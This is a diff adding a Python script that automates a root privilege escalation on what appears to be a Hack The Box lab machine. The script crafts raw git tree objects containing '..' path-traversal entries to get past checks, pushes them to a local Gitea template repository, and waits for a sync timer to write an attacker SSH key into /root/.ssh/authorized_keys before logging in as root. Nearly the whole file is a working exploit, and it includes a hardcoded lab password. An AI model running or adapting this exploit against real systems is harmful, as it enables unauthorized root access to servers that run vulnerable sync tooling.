@@ -1,0 +1,277 @@
+#!/usr/bin/env python3
+"""
+nexus_privesc.py
+
+Automates the Gitea template-sync privilege escalation on HTB "Nexus".
+
+Run this ON THE TARGET, as the low-privileged user (jones), once you
+already have a shell. It does not do any remote exploitation of Krayin
+or any network pivoting; that part (getting to jones) is assumed done.
+
+What it does, in order, matching the manual walkthrough:
+  1. Logs into the local Gitea API with the given credentials.
+  2. Creates a new repo and flags it as a template repo.
+  3. Clones it, then hand-crafts raw git objects (bypassing porcelain
+     path-traversal checks) so the tree contains a path like
+     ../../../../root/.ssh/authorized_keys pointing at a blob holding
+     your SSH public key.
+  4. Force-pushes that crafted commit.
+  5. Polls the sync log / waits for gitea-template-sync.timer to fire.
+  6. Attempts root SSH login with the matching private key.
+  7. On success, cats /root/root.txt (best-effort; ignores if denied).
+
+Usage (typical):
+    python3 nexus_privesc.py \
+        --gitea-url http://127.0.0.1:3000 \
+        --user jones --password 'y27xb3ha!!74GbR' \
+        --target-depth 4
+
+If the staging directory depth is different than expected, try
+--target-depth with a few different values (3, 4, 5) -- it controls
+how many ".." tree levels get prepended.
+"""
+
+import argparse
+import base64
+import hashlib
+import json
+import os
+import subprocess
+import sys
+import time
+import urllib.error
+import urllib.request
+import zlib
+
+
+def http_request(url, method="GET", data=None, user=None, password=None):
+    """Minimal authenticated HTTP helper using only stdlib (no external deps)."""
+    req = urllib.request.Request(url, method=method)
+    if user is not None:
+        token = base64.b64encode(f"{user}:{password}".encode()).decode()
+        req.add_header("Authorization", f"Basic {token}")
+    if data is not None:
+        body = json.dumps(data).encode()
+        req.add_header("Content-Type", "application/json")
+        req.data = body
+    try:
+        with urllib.request.urlopen(req, timeout=15) as resp:
+            raw = resp.read()
+            return resp.status, (json.loads(raw) if raw else None)
+    except urllib.error.HTTPError as e:
+        raw = e.read()
+        try:
+            return e.code, json.loads(raw)
+        except Exception:
+            return e.code, raw.decode(errors="replace")
+
+
+def create_template_repo(gitea_url, user, password, repo_name):
+    print(f"[*] Creating repo '{repo_name}' as {user} ...")
+    status, resp = http_request(
+        f"{gitea_url}/api/v1/user/repos",
+        method="POST",
+        data={"name": repo_name, "private": False, "auto_init": True},
+        user=user,
+        password=password,
+    )
+    if status not in (200, 201):
+        # Repo might already exist from a previous run; that's fine.
+        print(f"    create_repo status={status} (continuing; may already exist)")
+
+    print(f"[*] Flagging '{repo_name}' as a template repo ...")
+    status, resp = http_request(
+        f"{gitea_url}/api/v1/repos/{user}/{repo_name}",
+        method="PATCH",
+        data={"template": True},
+        user=user,
+        password=password,
+    )
+    if status != 200:
+        print(f"[!] Failed to set template flag, status={status}, resp={resp}")
+        sys.exit(1)
+
+    # Verify.
+    status, resp = http_request(
+        f"{gitea_url}/api/v1/repos/search?limit=50", user=user, password=password
+    )
+    repos = resp.get("data", resp) if isinstance(resp, dict) else resp
+    matches = [r for r in repos if r.get("name") == repo_name and r.get("template")]
+    if not matches:
+        print("[!] Could not verify template flag via API search; continuing anyway.")
+    else:
+        print("[+] Confirmed repo is flagged as a template.")
+
+
+def generate_keypair(key_path):
+    priv = key_path
+    pub = key_path + ".pub"
+    if os.path.exists(priv):
+        print(f"[*] Reusing existing keypair at {priv}")
+    else:
+        print(f"[*] Generating ed25519 keypair at {priv} ...")
+        subprocess.run(
+            ["ssh-keygen", "-t", "ed25519", "-f", priv, "-N", ""],
+            check=True,
+            stdout=subprocess.DEVNULL,
+        )
+    with open(pub) as f:
+        pubkey = f.read().strip() + "\n"
+    return priv, pubkey
+
+
+def clone_repo(gitea_url, user, password, repo_name, clone_dir):
+    if os.path.isdir(clone_dir):
+        print(f"[*] {clone_dir} already exists, removing for a clean clone ...")
+        subprocess.run(["rm", "-rf", clone_dir], check=True)
+    # Embed creds in the URL so the clone is non-interactive.
+    scheme, rest = gitea_url.split("://", 1)
+    auth_url = f"{scheme}://{user}:{password}@{rest}/{user}/{repo_name}.git"
+    print(f"[*] Cloning {repo_name} ...")
+    subprocess.run(["git", "clone", auth_url, clone_dir], check=True)
+
+
+def write_obj(repo_dir, data, obj_type):
+    """Hand-write a raw git object (blob/tree/commit), bypassing porcelain
+    validation. This mirrors `git hash-object`/`git mktree` internally but
+    lets us build tree entries (like '..') that the normal CLI refuses."""
+    header = f"{obj_type} {len(data)}".encode() + b"\x00"
+    store = header + data
+    sha = hashlib.sha1(store).hexdigest()
+    obj_dir = os.path.join(repo_dir, ".git", "objects", sha[:2])
+    os.makedirs(obj_dir, exist_ok=True)
+    obj_path = os.path.join(obj_dir, sha[2:])
+    if not os.path.exists(obj_path):
+        with open(obj_path, "wb") as f:
+            f.write(zlib.compress(store))
+    return sha
+
+
+def tree_entry(mode, name, sha):
+    return f"{mode} {name}".encode() + b"\x00" + bytes.fromhex(sha)
+
+
+def build_malicious_commit(repo_dir, pubkey_text, traversal_depth):
+    """Builds: README.md (cosmetic) + N levels of '..' wrapping
+    root/.ssh/authorized_keys -> blob containing the attacker pubkey."""
+    print(f"[*] Crafting malicious tree (traversal depth={traversal_depth}) ...")
+    key_blob = write_obj(repo_dir, pubkey_text.encode(), "blob")
+    readme_blob = write_obj(repo_dir, b"# Template\n", "blob")
+
+    ssh_tree = write_obj(repo_dir, tree_entry("100644", "authorized_keys", key_blob), "tree")
+    cur_tree = write_obj(repo_dir, tree_entry("40000", ".ssh", ssh_tree), "tree")
+    cur_tree = write_obj(repo_dir, tree_entry("40000", "root", cur_tree), "tree")
+
+    for _ in range(traversal_depth):
+        cur_tree = write_obj(repo_dir, tree_entry("40000", "..", cur_tree), "tree")
+
+    root_tree_data = (
+        tree_entry("100644", "README.md", readme_blob)
+        + tree_entry("40000", "..", cur_tree)
+    )
+    root_tree = write_obj(repo_dir, root_tree_data, "tree")
+
+    ts = int(time.time())
+    commit_text = (
+        f"tree {root_tree}\n"
+        f"author x <x@x> {ts} +0000\n"
+        f"committer x <x@x> {ts} +0000\n\n"
+        f"init\n"
+    )
+    commit_sha = write_obj(repo_dir, commit_text.encode(), "commit")
+
+    refs_dir = os.path.join(repo_dir, ".git", "refs", "heads")
+    os.makedirs(refs_dir, exist_ok=True)
+    with open(os.path.join(refs_dir, "main"), "w") as f:
+        f.write(commit_sha + "\n")
+
+    print(f"[+] Crafted commit {commit_sha}")
+    return commit_sha
+
+
+def push_repo(repo_dir):
+    print("[*] Pushing crafted commit (path-traversal warnings below are expected) ...")
+    result = subprocess.run(
+        ["git", "push", "-u", "origin", "main", "--force"],
+        cwd=repo_dir,
+        capture_output=True,
+        text=True,
+    )
+    print(result.stdout)
+    print(result.stderr)
+    if result.returncode != 0:
+        print("[!] git push failed.")
+        sys.exit(1)
+    print("[+] Push complete.")
+
+
+def wait_for_timer(seconds):
+    print(f"[*] Waiting {seconds}s for gitea-template-sync.timer to fire ...")
+    time.sleep(seconds)
+
+
+def try_root_ssh(priv_key_path, host="127.0.0.1", max_attempts=3, retry_delay=20):
+    for attempt in range(1, max_attempts + 1):
+        print(f"[*] Attempting root SSH login (try {attempt}/{max_attempts}) ...")
+        result = subprocess.run(
+            [
+                "ssh",
+                "-i", priv_key_path,
+                "-o", "IdentitiesOnly=yes",
+                "-o", "StrictHostKeyChecking=no",
+                "-o", "ConnectTimeout=5",
+                f"root@{host}",
+                "cat /root/root.txt 2>/dev/null || echo NO_FLAG_READ_BUT_LOGGED_IN",
+            ],
+            capture_output=True,
+            text=True,
+        )
+        out = result.stdout.strip()
+        if result.returncode == 0 and out:
+            print("[+] Root SSH login succeeded.")
+            print(f"[+] Output:\n{out}")
+            return True
+        print(f"    not ready yet (rc={result.returncode}); retrying in {retry_delay}s ...")
+        time.sleep(retry_delay)
+    print("[!] Root SSH login did not succeed after all attempts.")
+    print("    Try re-running with a different --target-depth (e.g. 3 or 5),")
+    print("    or check /var/log/template-sync.log if readable.")
+    return False
+
+
+def main():
+    parser = argparse.ArgumentParser(description=__doc__)
+    parser.add_argument("--gitea-url", default="http://127.0.0.1:3000")
+    parser.add_argument("--user", required=True, help="Gitea/SSH username, e.g. jones")
+    parser.add_argument("--password", required=True, help="Gitea/SSH password")
+    parser.add_argument("--repo-name", default="pwn")
+    parser.add_argument("--clone-dir", default=os.path.expanduser("~/pwn"))
+    parser.add_argument("--key-path", default="/tmp/.k")
+    parser.add_argument(
+        "--target-depth",
+        type=int,
+        default=4,
+        help="Number of '..' tree levels to prepend (adjust if staging dir depth differs)",
+    )
+    parser.add_argument(
+        "--wait-seconds",
+        type=int,
+        default=65,
+        help="How long to sleep before trying root SSH (timer fires ~every 60s)",
+    )
+    parser.add_argument(
+        "--ssh-host", default="127.0.0.1", help="Where to SSH as root once the key lands"
+    )
+    args = parser.parse_args()
+
+    create_template_repo(args.gitea_url, args.user, args.password, args.repo_name)
+    priv_key, pubkey_text = generate_keypair(args.key_path)
+    clone_repo(args.gitea_url, args.user, args.password, args.repo_name, args.clone_dir)
+    build_malicious_commit(args.clone_dir, pubkey_text, args.target_depth)
+    push_repo(args.clone_dir)
+    wait_for_timer(args.wait_seconds)
+    try_root_ssh(priv_key, host=args.ssh_host)
+
+
+if __name__ == "__main__":
+    main()
